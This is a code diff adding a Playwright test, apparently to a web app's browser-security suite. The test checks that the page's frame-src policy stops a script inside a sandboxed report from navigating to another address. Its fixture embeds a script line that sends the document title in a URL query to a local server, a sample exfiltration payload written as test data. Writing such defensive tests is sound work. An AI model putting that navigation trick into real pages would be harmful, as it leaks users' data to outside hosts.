@@ -370,6 +370,44 @@ test.describe("a hostile script", () => {
       await expect(page).toHaveURL(/\/library\/long$/)
     }
   )
+  // Neither the sandbox nor the report's own policy holds a frame back from another address,
+  // which could carry what stands in the report. `frame-src` of the page does.
+  watched(
+    "a script inside a report cannot take its frame, and what it knows, to another site",
+    async ({ page, blocked }) => {
+      await fakeLibrary(page)
+      const arrived: string[] = []
+      const outside = createServer((request, answer) => {
+        arrived.push(request.url ?? "")
+        answer.end("ok")
+      })
+      await new Promise<void>((done) => outside.listen(0, "127.0.0.1", done))
+      const { port } = outside.address() as AddressInfo
+      const html = frameHtml({
+        ...{ title: LONG, css: "", body: "Not yet" },
+        script: `location.href = "http://127.0.0.1:${port}/?" + encodeURIComponent(document.title)`,
+      })
+      await page.route("**/api/artifacts/long?*", (route) =>
+        route.fulfill({
+          json: {
+            ...{ version: 1, html },
+            report: {
+              ...{ id: "long", title: LONG, kind: "other", period: null },
+              ...{ begins: "", createdTs: 1, updatedTs: 1, conversation: null },
+              versions: [{ version: 1, madeTs: 1 }],
+            },
+          },
+        })
+      )
+      await open(page, "/library/long")
+      await expect
+        .poll(() => blocked.some((one) => one.includes(`:${port}`)))
+        .toBe(true)
+      await fetch(`http://127.0.0.1:${port}/ends`)
+      expect(arrived).toEqual(["/ends"])
+      outside.close()
+    }
+  )
 })
 
 watched(
